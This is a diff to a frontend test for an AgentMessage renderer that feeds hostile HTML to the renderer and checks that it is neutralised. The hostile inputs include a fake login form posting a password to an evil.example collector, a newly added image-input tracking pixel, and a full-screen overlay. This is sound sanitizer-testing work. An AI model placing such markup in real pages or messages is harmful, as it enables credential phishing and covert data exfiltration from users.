@@ -91,7 +91,7 @@ describe('AgentMessage', () => {
 				'',
 				'<div style="position:fixed;inset:0;z-index:9999">overlay</div> <p class="fixed inset-0" id="app">classes</p>',
 				'',
-				'<form action="https://evil.example/collect"><input type="password"><button>Log in</button></form>',
+				'<form action="https://evil.example/collect"><input type="password"><button>Log in</button></form> <input type=image src="https://evil.example/pixel">',
 				'',
 				'after an inline <pre> a raw <style x=1 y=2',
 			].join('\n'),
@@ -101,7 +101,7 @@ describe('AgentMessage', () => {
 		expect(eventHandlerAttributes(container)).toEqual([])
 		expect(scriptUrls(container)).toEqual([])
 		expect(hostStylingAttributes(container)).toEqual([])
-		expect(Array.from(container.querySelectorAll('input')).map((input) => input.outerHTML)).toEqual(['<input type="checkbox" disabled="">'])
+		expect(Array.from(container.querySelectorAll('input')).map((input) => input.outerHTML)).toEqual(['<input type="checkbox" disabled="">', '<input type="checkbox" disabled="">'])
 		expect(container.textContent).toContain('Hello')
 	})
 
